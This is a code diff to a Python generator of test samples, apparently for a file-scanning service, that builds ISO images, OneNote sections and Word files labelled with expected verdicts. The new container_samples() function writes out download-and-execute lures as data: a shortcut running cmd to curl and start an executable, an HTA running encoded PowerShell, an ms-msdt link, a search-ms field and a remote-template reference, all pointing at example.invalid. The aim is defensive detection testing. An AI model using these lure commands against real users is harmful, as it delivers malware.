@@ -98,6 +98,46 @@ def shortcut(target, arguments='', icon='', show=1):
     return header + info + strings
 
 
+def iso(files):
+    """A minimal ISO 9660 disk image holding files in its root folder (no Joliet). Nothing in it is run."""
+    sector = 2048
+
+    def both16(n):
+        return struct.pack('<H', n) + struct.pack('>H', n)
+
+    def both32(n):
+        return struct.pack('<I', n) + struct.pack('>I', n)
+
+    def record(name, extent, size, folder=False):
+        body = (both32(extent) + both32(size) + bytes([126, 1, 1, 0, 0, 0, 0]) + bytes([2 if folder else 0, 0, 0])
+                + both16(1) + bytes([len(name)]) + name)
+        raw = bytes([0]) + body
+        raw += b'\0' * ((len(raw) + 1) % 2)  # records have an even length, padding included
+        return bytes([len(raw) + 1]) + raw
+
+    first_data = 21
+    extents, at = [], first_data
+    for _, data in files:
+        extents.append(at)
+        at += max(1, -(-len(data) // sector))
+    at = max(at, 32)  # readers look ahead 8 sectors past the descriptors
+    root = record(b'\0', 20, sector, True) + record(b'\1', 20, sector, True)
+    for (name, data), extent in zip(files, extents):
+        root += record(name.upper().encode('ascii') + b';1', extent, len(data))
+    root = root.ljust(sector, b'\0')
+    path_table_l = bytes([1, 0]) + struct.pack('<IH', 20, 1) + b'\0\0'
+    path_table_m = bytes([1, 0]) + struct.pack('>IH', 20, 1) + b'\0\0'
+    pvd = (bytes([1]) + b'CD001' + bytes([1, 0]) + b' ' * 32 + b'SAMPLE'.ljust(32) + b'\0' * 8 + both32(at) + b'\0' * 32
+           + both16(1) + both16(1) + both16(sector) + both32(len(path_table_l)) + struct.pack('<II', 18, 0)
+           + struct.pack('>II', 19, 0) + record(b'\0', 20, sector, True))
+    pvd = pvd.ljust(881, b' ') + bytes([1])
+    image = b'\0' * (16 * sector) + pvd.ljust(sector, b'\0') + (bytes([255]) + b'CD001' + bytes([1])).ljust(sector, b'\0')
+    image += path_table_l.ljust(sector, b'\0') + path_table_m.ljust(sector, b'\0') + root
+    for _, data in files:
+        image += data.ljust(max(1, -(-len(data) // sector)) * sector, b'\0')
+    return image.ljust(at * sector, b'\0')
+
+
 def script(text, encoding='utf-8'):
     return text.encode(encoding)
 
@@ -116,7 +156,7 @@ def samples():
         ('Fatura.zip', zipped([('Fatura.pdf.exe', b'MZ' + b'\0' * 64)]), {'suspicious', 'malicious'}),
         ('photos.zip', zipped([('tatil/deniz.jpg', b'\xff\xd8\xff\xe0'), ('tatil/notlar.txt', b'merhaba')]), {'not_found', 'unknown'}),
         ('odeme.html', f'<html><body><a href="{GOOGLE_TEST_PHISHING}">Öde</a></body></html>'.encode(), {'malicious'}),
-    ] + shortcut_and_script_samples()
+    ] + shortcut_and_script_samples() + container_samples()
 
 
 def shortcut_and_script_samples():
@@ -149,22 +189,63 @@ def shortcut_and_script_samples():
     ]
 
 
-def docx(text, link):
-    """A minimal Word document with one paragraph and one link, without macros."""
-    rels = ('<?xml version="1.0" encoding="UTF-8"?><Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships">'
-            '<Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/officeDocument" Target="word/document.xml"/>'
-            '</Relationships>')
-    doc_rels = ('<?xml version="1.0" encoding="UTF-8"?><Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships">'
-                f'<Relationship Id="rId9" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/hyperlink" Target="{link}" TargetMode="External"/>'
-                '</Relationships>')
+def docx(text, link, template=None, field=None):
+    """A minimal Word document with one paragraph and one link, without macros.
+
+    template: the address of a remote template; field: a field code added to the text.
+    """
+    relationships = ('<?xml version="1.0" encoding="UTF-8"?>'
+                     '<Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships">{}</Relationships>')
+    kind = 'http://schemas.openxmlformats.org/officeDocument/2006/relationships/'
+    rels = relationships.format(f'<Relationship Id="rId1" Type="{kind}officeDocument" Target="word/document.xml"/>')
+    doc_rels = relationships.format(f'<Relationship Id="rId9" Type="{kind}hyperlink" Target="{link}" TargetMode="External"/>')
     types = ('<?xml version="1.0" encoding="UTF-8"?><Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types">'
              '<Default Extension="rels" ContentType="application/vnd.openxmlformats-package.relationships+xml"/>'
              '<Default Extension="xml" ContentType="application/xml"/>'
              '<Override PartName="/word/document.xml" ContentType="application/vnd.openxmlformats-officedocument.wordprocessingml.document.main+xml"/></Types>')
     body = ('<?xml version="1.0" encoding="UTF-8"?><w:document xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main" '
             'xmlns:r="http://schemas.openxmlformats.org/officeDocument/2006/relationships"><w:body><w:p><w:hyperlink r:id="rId9"><w:r><w:t>'
-            f'{text}</w:t></w:r></w:hyperlink></w:p></w:body></w:document>')
-    return zipped([('[Content_Types].xml', types), ('_rels/.rels', rels), ('word/document.xml', body), ('word/_rels/document.xml.rels', doc_rels)])
+            f'{text}</w:t></w:r></w:hyperlink></w:p>'
+            + (f'<w:p><w:r><w:instrText xml:space="preserve"> {field} </w:instrText></w:r></w:p>' if field else '')
+            + '</w:body></w:document>')
+    parts = [('[Content_Types].xml', types), ('_rels/.rels', rels), ('word/document.xml', body), ('word/_rels/document.xml.rels', doc_rels)]
+    if template:
+        parts.append(('word/_rels/settings.xml.rels',
+                      relationships.format(f'<Relationship Id="rId1" Type="{kind}attachedTemplate" Target="{template}" TargetMode="External"/>')))
+    return zipped(parts)
+
+
+def container_samples():
+    """Disk images, Office files that pull things in, OneNote sections and a virtual disk; all harmless."""
+    import base64
+    risky, clean = {'suspicious', 'high_risk', 'malicious'}, {'not_found', 'unknown'}
+    encoded = base64.b64encode('iwr http://example.invalid/a.exe -OutFile a.exe; Start-Process a.exe'.encode('utf-16-le')).decode()
+    lure = shortcut(r'C:\Windows\System32\cmd.exe', '/c curl -o %TEMP%\\f.exe http://example.invalid/f.exe & start %TEMP%\\f.exe')
+    jpeg = b'\xff\xd8\xff\xe0\x00\x10JFIF\x00' + b'\x00' * 64
+    png = b'\x89PNG\r\n\x1a\n' + b'\x00' * 64
+    return [
+        ('Fatura.iso', iso([('Fatura.pdf.lnk', lure), ('Oku.txt', b'Faturaniz ektedir.')]), risky),
+        ('Kargo.img', iso([('Kargo_Takip.exe', b'MZ' + b'\0' * 62)]), risky),
+        ('Teklif.docx', docx('Teklif', 'https://www.example.com/', template='http://example.invalid/t.dotm'), risky),
+        ('Belge.docx', docx('Belge', 'ms-msdt:/id PCWDiagnostic /skip force /param x'), risky),
+        ('Dekont.docx', docx('Dekont', 'https://www.example.com/', field='HYPERLINK "search-ms:query=dekont&amp;crumb=location:\\\\example.invalid\\s"'), risky),
+        ('Fatura.one', onenote([('Fatura.hta', f'<html><script>new ActiveXObject("WScript.Shell").Run("powershell -enc {encoded}", 0)</script></html>'.encode())]), risky),
+        ('Odeme.one', onenote([('Goruntule.bat', b'@echo off\r\nstart notepad\r\n')]), risky),
+        ('Yedek.vhd', b'conectix' + b'\0' * 504, risky),
+        ('Tatil.iso', iso([('deniz.jpg', jpeg), ('notlar.txt', b'merhaba')]), clean),
+        ('Toplanti.one', onenote([('foto.png', png)], text='Kurulum icin setup.exe calistir'), clean),
+    ]
+
+
+def onenote(files, text=''):
+    """A OneNote-style section: the file header and one stored-file object per (name, bytes). Never opened."""
+    body = bytes.fromhex('e4525c7b8cd8a74daeb15378d02996d3') + b'\0' * 1008
+    body += text.encode('utf-16-le') + b'\0' * 16
+    for name, data in files:
+        body += name.encode('utf-16-le') + b'\0' * 16
+        body += bytes.fromhex('e716e3bd65261145a4c48d4d0b7a9eac') + struct.pack('<QIQ', len(data), 0, 0) + data
+        body += bytes.fromhex('22a7fcea95a1724f9f4ec5c3e6dde8d4') + b'\0' * (-len(data) % 8)
+    return body
 
 
 def main():
